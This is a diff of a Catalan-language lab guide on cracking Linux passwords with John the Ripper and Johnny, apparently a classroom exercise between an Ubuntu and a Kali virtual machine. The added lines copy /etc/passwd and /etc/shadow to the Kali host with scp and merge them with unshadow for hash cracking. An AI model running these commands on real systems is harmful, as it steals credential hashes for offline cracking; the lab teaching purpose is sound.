@@ -31,11 +31,6 @@ Instal·lem John the Ripper i Johnny:
 sudo apt install john johnny
 ```
 
-Comprovem la instal·lació:
-
-```bash
-john --version
-```
 
 Consultem la IP de Kali:
 
@@ -47,21 +42,22 @@ ip a
 
 **[CAPTURA 5 – IP de Kali Linux]**
 
-## 4. Preparació dels fitxers
+## 4. Copiem els fitxers
 
-Identifiquem els fitxers principals dels comptes de Linux:
+copiem els fitxers /etc/passwd i /etc/shadow de la màquina Ubuntu a Kali.
 
 ```bash
-ls -l /etc/passwd /etc/shadow
+scp /etc/passwd kali@10.0.2.3:.
+scp /etc/shadow kali@10.0.2.3:.
 ```
-
-Consultem informació general dels usuaris:
+combinem els fitxers passwd i shadow en un únic fitxer perquè John the Ripper pugui analitzar els hashes.
 
 ```bash
-cat /etc/passwd
+unshadow passwd shadow > passwords-bcn05
 ```
 
 **[CAPTURA 6 – Fitxers i permisos]**
+**[CAPTURA 7 – unshadow]**
 
 ## 5. Utilització de Johnny
 
@@ -71,11 +67,6 @@ Obrim Johnny des de la terminal:
 johnny
 ```
 
-També podem consultar l'ajuda de John:
-
-```bash
-john --help
-```
 
 **[CAPTURA 7 – Inici de Johnny]**
 
